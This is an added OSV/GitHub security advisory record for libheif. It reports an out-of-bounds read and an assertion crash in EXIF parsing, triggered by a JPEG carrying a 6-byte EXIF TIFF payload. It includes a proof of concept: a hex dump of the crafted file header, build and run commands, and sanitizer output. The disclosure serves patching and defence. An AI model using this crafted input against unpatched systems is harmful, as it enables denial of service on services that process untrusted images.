@@ -1,0 +1,63 @@
+{
+  "modified": "2026-05-19T18:37:22Z",
+  "published": "2026-05-19T18:37:22Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-jh2w-m72q-q595",
+  "details": "### Summary\r\nA malformed JPEG containing a short EXIF TIFF payload can trigger memory-safety failures in libheif’s EXIF parsing path.\r\nThe bug is reachable from normal JPEG processing (heifio/decoder_jpeg.cc -\u003e read_exif_orientation_tag -\u003e find_exif_tag -\u003e read32)\r\nand causes:\r\n\r\n1. assertion-based crash (DoS) in assert-enabled builds, and\r\n2. out-of-bounds read in release-like builds with assertions disabled (NDEBUG)\r\n\r\n### Details\r\n#### vulnerable code\r\n**FIle**: `heifio/exif.cc`\r\n**Line**: 170 - `find_exif_tag` function\r\n```\r\n  // read TIFF header\r\n\r\n  if (size \u003c 4) {\r\n    return 0;\r\n  }\r\n```\r\nIn `heifio/exif.cc`, `find_exif_tag()` checks only when `size \u003c 4`,  but then unconditionally calls:\r\n```\r\noffset = read32(exif, size, 4, littleEndian);\r\n```\r\n\r\n`read32(..., pos=4, ...)` requires at least 8 bytes (`size \u003e= 8`), because it reads 4 bytes starting at offset 4.\r\n\r\nWhen EXIF payload size is 4..7 bytes (for example 6 bytes), this call is invalid:\r\n\r\n1. In assert-enabled builds, `read32` hits `assert(pos \u003c= size - 4)` and aborts.\r\n2. In release-like builds (`NDEBUG`), assert is removed and `p[2]/p[3]` become out-of-bounds reads.\r\n\r\nThis is reachable because EXIF bytes are copied from JPEG APP1 marker data and passed to function:\r\n```\r\nread_exif_orientation_tag(exifData.data(), exifData.size()).\r\n```\r\n\r\n### PoC\r\n#### Environment\r\n``` \r\nOS: Ubuntu Linux x86-64\r\nCompiler: g++ (GNU C++), Ubuntu toolchain\r\nBuild mode A (DoS): -O0 -g (assert enabled)\r\nBuild mode B (OOB read): -O1 -g -DNDEBUG -fsanitize=address,undefined -fno-omit-frame-pointer\r\n```\r\n#### make PoC jpeg file\r\nA JPEG file is crafted with an intentionally short EXIF TIFF payload (6 bytes). The same PoC file is used for both DoS and OOB-read validation.\r\n```\r\nxxd poc/mal_short_exif.jpg | head -n 5\r\n00000000: ffd8 ffe1 000e 4578 6966 0000 4949 2a00  ......Exif..II*.\r\n00000010: 0100 ffe0 0010 4a46 4946 0001 0100 0001  ......JFIF......\r\n00000020: 0001 0000 ffdb 0043 0008 0606 0706 0508  .......C........\r\n00000030: 0707 0709 0908 0a0c 140d 0c0b 0b0c 1912  ................\r\n00000040: 130f 141d 1a1f 1e1d 1a1c 1c20 242e 2720  ........... $.'\r\n```\r\n- `ffe1` → APP1 marker\r\n- `000e` → APP1 length                                    (14 bytes, including the 2-byte length field itself)\r\n- `4578 6966 0000`  -\u003e \"Exif\\0\\0\"                     (6 bytes)\r\n- `4949 2a00 0100`  -\u003e Exif blob - Tiff data      (6 bytes)\r\n\r\n\u003cbr\u003e\r\n\r\n#### 1. Reproduction (DoS / assert-enabled)\r\n##### build\r\n```\r\ncmake -S . -B build-dbg \\\r\n    -DCMAKE_BUILD_TYPE=Debug \\\r\n    -DWITH_EXAMPLES=ON \\\r\n    -DWITH_X265=ON \\\r\n    -DWITH_AOM_ENCODER=OFF \\\r\n    -DWITH_AOM_DECODER=OFF\r\n    \r\ncmake --build build-dbg -j\r\n```\r\n##### Run and result \r\n```\r\n# Run\r\n./build-dbg/examples/heif-enc /tmp/mal_short_exif.jpg -o /tmp/out.heic\r\n\r\n# result\r\n./build-dbg/examples/heif-enc /tmp/mal_short_exif.jpg -o /tmp/out.heic\r\nheif-enc: /home/nagoX/bugbounty/nuclei/libheif/source/heifio/exif.cc:41: uint32_t read32(const uint8_t *, uint32_t, uint32_t, bool): A\r\nssertion `pos \u003c= size - 4' failed.\r\n[1]    1706988 IOT instruction  ./build-dbg/examples/heif-enc /tmp/mal_short_exif.jpg -o /tmp/out.heic\r\n```\r\n\r\n#### 2. Reproduction (OOB read / release-like with ASan)\r\n##### build\r\n```\r\ncmake -S . -B build-asan \\\r\n  -DCMAKE_BUILD_TYPE=RelWithDebInfo \\\r\n  -DWITH_EXAMPLES=ON \\\r\n  -DWITH_X265=ON \\\r\n  -DCMAKE_C_FLAGS=\"-O1 -g -DNDEBUG -fsanitize=address,undefined -fno-omit-frame-pointer\" \\\r\n  -DCMAKE_CXX_FLAGS=\"-O1 -g -DNDEBUG -fsanitize=address,undefined -fno-omit-frame-pointer\" \\\r\n  -DCMAKE_EXE_LINKER_FLAGS=\"-fsanitize=address,undefined\"\r\ncmake --build build-asan -j\r\n```\r\n##### Run\r\n```\r\nASAN_OPTIONS=halt_on_error=1:abort_on_error=1 \\\r\n  ./build-asan/examples/heif-enc /tmp/mal_short_exif.jpg -o /tmp/out.heic\r\n```\r\n###### Sanitizer output\r\n```\r\n└─(03:22:08 on master ✭)──\u003e ASAN_OPTIONS=halt_on_error=1:abort_on_error=1 \\                                           ──(Tue,Apr07)─┘\r\n    ./build-asan/examples/heif-enc /tmp/mal_short_exif.jpg -o /tmp/out.heic\r\n==1708412==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x602000000277 at pc 0x00000057b2a1 bp 0x7ffd952de720 sp 0x7ffd952\r\nde718\r\nREAD of size 1 at 0x602000000277 thread T0\r\n    #0 0x57b2a0 in read32(unsigned char const*, unsigned int, unsigned int, bool) /home/nagoX/bugbounty/nuclei/libheif/source/heifio/e\r\nxif.cc:46:33\r\n    #1 0x57a7fb in find_exif_tag(unsigned char const*, unsigned int, unsigned short, bool*) /home/nagoX/bugbounty/nuclei/libheif/sourc\r\ne/heifio/exif.cc:192:12\r\n    #2 0x57b577 in read_exif_orientation_tag(unsigned char const*, unsigned int) /home/nagoX/bugbounty/nuclei/libheif/source/heifio/ex\r\nif.cc:250:18\r\n    #3 0x56fcfb in loadJPEG(char const*, InputImage*) /home/nagoX/bugbounty/nuclei/libheif/source/heifio/decoder_jpeg.cc:280:51\r\n    #4 0x4e21b5 in load_image(std::__cxx11::basic_string\u003cchar, std::char_traits\u003cchar\u003e, std::allocator\u003cchar\u003e \u003e const\u0026, int) /home/nagoX\r\n/bugbounty/nuclei/libheif/source/examples/heif_enc.cc:925:22\r\n    #5 0x4edeec in do_encode_images(heif_context*, heif_encoder*, heif_encoding_options*, std::vector\u003cstd::__cxx11::basic_string\u003cchar,\r\n std::char_traits\u003cchar\u003e, std::allocator\u003cchar\u003e \u003e, std::allocator\u003cstd::__cxx11::basic_string\u003cchar, std::char_traits\u003cchar\u003e, std::allocato\r\nr\u003cchar\u003e \u003e \u003e \u003e const\u0026) /home/nagoX/bugbounty/nuclei/libheif/source/examples/heif_enc.cc:2287:21\r\n    #6 0x4eb5d4 in main /home/nagoX/bugbounty/nuclei/libheif/source/examples/heif_enc.cc:2117:11\r\n    #7 0x76ad0c229d8f in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\r\n    #8 0x76ad0c229e3f in __libc_start_main csu/../csu/libc-start.c:392:3\r\n    #9 0x42d734 in _start (/home/nagoX/bugbounty/nuclei/libheif/source/build-asan/examples/heif-enc+0x42d734)\r\n\r\n0x602000000277 is located 1 bytes to the right of 6-byte region [0x602000000270,0x602000000276)\r\nallocated by thread T0 here:\r\n    #0 0x4dc3dd in operator new(unsigned long) (/home/nagoX/bugbounty/nuclei/libheif/source/build-asan/examples/heif-enc+0x4dc3dd)\r\n    #1 0x56b405 in std::_Vector_base\u003cunsigned char, std::allocator\u003cunsigned char\u003e \u003e::_M_allocate(unsigned long) /usr/bin/../lib/gcc/x8\r\n6_64-linux-gnu/11/../../../../include/c++/11/bits/stl_vector.h:346:20\r\n    #2 0x56b405 in std::vector\u003cunsigned char, std::allocator\u003cunsigned char\u003e \u003e::_M_default_append(unsigned long) /usr/bin/../lib/gcc/x8\r\n    6_64-linux-gnu/11/../../../../include/c++/11/bits/vector.tcc:635:34\r\n    #3 0x56f117 in ReadEXIFFromJPEG(jpeg_decompress_struct*, std::vector\u003cunsigned char, std::allocator\u003cunsigned char\u003e \u003e\u0026) /home/nagoX/\r\nbugbounty/nuclei/libheif/source/heifio/decoder_jpeg.cc:212:16\r\n    #4 0x56fc94 in loadJPEG(char const*, InputImage*) /home/nagoX/bugbounty/nuclei/libheif/source/heifio/decoder_jpeg.cc:277:27\r\n    #5 0x4e21b5 in load_image(std::__cxx11::basic_string\u003cchar, std::char_traits\u003cchar\u003e, std::allocator\u003cchar\u003e \u003e const\u0026, int) /home/nagoX\r\n/bugbounty/nuclei/libheif/source/examples/heif_enc.cc:925:22\r\n    #6 0x4edeec in do_encode_images(heif_context*, heif_encoder*, heif_encoding_options*, std::vector\u003cstd::__cxx11::basic_string\u003cchar,\r\n std::char_traits\u003cchar\u003e, std::allocator\u003cchar\u003e \u003e, std::allocator\u003cstd::__cxx11::basic_string\u003cchar, std::char_traits\u003cchar\u003e, std::allocato\r\nr\u003cchar\u003e \u003e \u003e \u003e const\u0026) /home/nagoX/bugbounty/nuclei/libheif/source/examples/heif_enc.cc:2287:21\r\n    #7 0x4eb5d4 in main /home/nagoX/bugbounty/nuclei/libheif/source/examples/heif_enc.cc:2117:11\r\n    #8 0x76ad0c229d8f in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16\r\n\r\nSUMMARY: AddressSanitizer: heap-buffer-overflow /home/nagoX/bugbounty/nuclei/libheif/source/heifio/exif.cc:46:33 in read32(unsigned ch\r\nar const*, unsigned int, unsigned int, bool)\r\nShadow bytes around the buggy address:\r\n  0x0c047fff7ff0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\r\n  0x0c047fff8000: fa fa 00 00 fa fa 00 00 fa fa fd fd fa fa 00 00\r\n  0x0c047fff8010: fa fa 00 fa fa fa 00 00 fa fa 00 fa fa fa 00 00\r\n  0x0c047fff8020: fa fa 00 00 fa fa 00 fa fa fa 00 00 fa fa 00 fa\r\n  0x0c047fff8030: fa fa 00 fa fa fa fd fd fa fa 00 00 fa fa 00 00\r\n=\u003e0x0c047fff8040: fa fa 00 00 fa fa fd fa fa fa 00 00 fa fa[06]fa\r\n  0x0c047fff8050: fa fa 06 fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x0c047fff8060: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x0c047fff8070: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x0c047fff8080: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\n  0x0c047fff8090: fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa fa\r\nShadow byte legend (one shadow byte represents 8 application bytes):\r\n  Addressable:           00\r\n  Partially addressable: 01 02 03 04 05 06 07\r\n  Heap left redzone:       fa\r\n  Freed heap region:       fd\r\n  Stack left redzone:      f1\r\n  Stack mid redzone:       f2\r\n  Stack right redzone:     f3\r\n  Stack after return:      f5\r\n  Stack use after scope:   f8\r\n  Global redzone:          f9\r\n  Global init order:       f6\r\n  Poisoned by user:        f7\r\n  Container overflow:      fc\r\n  Array cookie:            ac\r\n  Intra object redzone:    bb\r\n  ASan internal:           fe\r\n  Left alloca redzone:     ca\r\n  Right alloca redzone:    cb\r\n==1708412==ABORTING\r\n[1]    1708412 IOT instruction  ASAN_OPTIONS=halt_on_error=1:abort_on_error=1 ./build-asan/examples/heif-enc\r\n```\r\n\r\n### Impact\r\n**Type**: Memory safety bug with reliable availability impact.\r\n\r\n1. DoS impact:\r\n- Crafted JPEG can crash applications/services that process untrusted JPEG EXIF metadata through this path.\r\n\r\n2. OOB-read impact:\r\n- Confirmed out-of-bounds read in release-like builds.\r\n\r\n**Who is impacted**:\r\n- Any application/library integration using the affected libheif JPEG EXIF parsing path on untrusted input.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "imagemagick",
+        "purl": "pkg:dhi/imagemagick"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.22.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": "strukturag/libheif"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "libheif",
+        "purl": "pkg:dhi/libheif"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.22.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": "strukturag/libheif"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/strukturag/libheif/security/advisories/GHSA-jh2w-m72q-q595"
+    }
+  ]
+}
